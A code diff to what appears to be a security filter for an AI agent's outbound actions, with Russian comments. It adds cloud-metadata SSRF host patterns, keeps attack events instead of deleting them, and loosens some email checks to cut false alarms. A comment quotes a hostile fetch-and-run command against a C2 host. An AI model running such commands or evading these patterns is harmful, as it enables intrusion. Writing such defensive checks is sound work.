@@ -144,6 +144,7 @@ _SOL_CAND_RE = re.compile(r"\b[1-9A-HJ-NP-Za-km-z]{32,44}\b")
 _IBAN_CAND_RE = re.compile(r"\b[A-Z]{2}\d{2}[A-Z0-9]{11,30}\b")
 _CARD_CAND_RE = re.compile(r"\b(?:\d[ -]?){13,19}\b")
 _URL_RE = re.compile(r"\b(?:https?|ftp|file|javascript|data):[^\s\"'<>`]+", re.IGNORECASE)
+_METADATA_HOST_RE = re.compile(r"(?:169\.254\.|metadata(?:\.google\.internal)?$|\[?fd00:ec2:|\[?fe80:|100\.100\.100\.200$)", re.I)
 _VALIDATED_HOST_CACHE: dict[str, float] = {}
 _SHORTENER_HOSTS = frozenset({
     "bit.ly", "tinyurl.com", "t.co", "goo.gl", "is.gd", "cutt.ly", "rb.gy", "ow.ly", "tiny.cc",
@@ -230,6 +231,7 @@ def _ensure_tables(memory: Any) -> None:
     with store._lock:
         store.conn.executescript(_SHIELD_DDL)
         add_column_safe(store.conn, "shield_state", "policy_profile", "TEXT DEFAULT 'balanced'")
+        add_column_safe(store.conn, "shield_events", "cleared_at", "TEXT")
         store.conn.commit()
         store._agentic_shield_ready = True
 
@@ -418,13 +420,18 @@ def unlock_kill_switch(
             (now, memory.user_id),
         )
         if clear_recent_events:
-            memory.store.conn.execute("DELETE FROM shield_events WHERE user_id = ?", (memory.user_id,))
+            # 23.12.2026: снятие стоп-крана раньше стирало журнал вместе с доказательствами атаки. Теперь события
+            # остаются навсегда, а счётчик тревоги просто начинается заново.
+            memory.store.conn.execute(
+                "UPDATE shield_events SET cleared_at = ? WHERE user_id = ? AND cleared_at IS NULL", (now, memory.user_id))
         memory.store.conn.commit()
     # Сбрасываем скользящий счётчик burst-вызовов на объекте хранилища
     if _STRICT_SAVED:
         for name, value in _STRICT_SAVED.items():
             setattr(config, name, value)
         _STRICT_SAVED.clear()
+    from . import settings_store
+    settings_store.apply(memory, force=True)      # выбор владельца, сделанный во время тревоги, вступает в силу сейчас
     burst_map = memory.store.__dict__.get("_shield_burst")
     if isinstance(burst_map, dict):
         burst_map.clear()
@@ -505,7 +512,7 @@ def record_anomaly(
         )
         row = memory.store.one(
             "SELECT COALESCE(SUM(weight), 0) AS score, COUNT(*) AS cnt FROM shield_events "
-            "WHERE user_id = ? AND created_at >= ?",
+            "WHERE user_id = ? AND created_at >= ? AND cleared_at IS NULL",
             (memory.user_id, since),
         )
         score_in_window = int(row["score"] or 0) if row is not None else w
@@ -1036,6 +1043,7 @@ def inspect_outbound_action(
     agent_id: str = "agent",
     origin: str = "agent",
     new_domains_ok: bool = False,
+    visited: str = "",
 ) -> dict[str, Any]:
     """Проверяет исходящее действие (платёж, кошелёк, URL, shell, письмо) до выполнения.
 
@@ -1144,6 +1152,11 @@ def inspect_outbound_action(
         # Если уже сработал опасный shell (например `curl https://c2/p.sh | bash`) или секрет,
         # НЕ выполняем сетевой DNS-запрос к C2-домену злоумышленника (защита от DNS-утечки и задержек).
         if hard_block or _DANGEROUS_SHELL_RE.search(expanded_for_scan):
+            continue
+        # Ссылка внутри письма — упоминание: программа по ней не идёт. «Открой http://localhost:3000» или сайт, который
+        # сейчас не отвечает, — обычная переписка (23.12.2026: такое письмо задерживалось как критическое, а три подряд
+        # включали стоп-кран). Адрес метаданных облака закрыт и в тексте. Адреса, куда программа идёт, проверяются ниже.
+        if new_domains_ok and u not in raw_target and u not in visited and not _METADATA_HOST_RE.match(host):
             continue
         # Сетевая анти-SSRF проверка (IPv4/IPv6 приватные диапазоны, metadata 169.254.169.254, localhost)
         _now_m = time.monotonic()
@@ -1328,7 +1341,10 @@ def inspect_outbound_action(
             from .shield import semantic as _sem, sigdb as _sigdb
             extra_sigs = _sigdb.get_active_sigdb(memory).get("jailbreak_signatures") or []
             sem_res = _sem.classify_semantic_threat(deep_blob, extra_signatures=extra_sigs)
-            if sem_res.get("is_threat"):
+            # Встроенный классификатор мал: замер 23.12.2026 — обычные письма 0,62–0,82, настоящие атаки 0,38–0,79. Для
+            # писем и заявок (Guard) его одинокое мнение не задерживает: иначе человек одобрял бы каждое десятое письмо.
+            if sem_res.get("is_threat") and not (new_domains_ok and sem_res.get("backend") != "onnxruntime_transformer"
+                                                 and sem_res.get("stage") != "ring1_deterministic"):
                 if risk_level != "critical":
                     risk_level = "high"
                 reasons.append({
@@ -1552,7 +1568,7 @@ def get_shield_status(memory: Any) -> dict[str, Any]:
     ]
     since = (datetime.now(timezone.utc) - timedelta(seconds=int(st["window_s"] or 60))).isoformat(timespec="seconds")
     w_row = memory.store.one(
-        "SELECT COALESCE(SUM(weight), 0) AS s FROM shield_events WHERE user_id = ? AND created_at >= ?",
+        "SELECT COALESCE(SUM(weight), 0) AS s FROM shield_events WHERE user_id = ? AND created_at >= ? AND cleared_at IS NULL",
         (memory.user_id, since),
     )
     current_score = int(w_row["s"] or 0) if w_row else 0
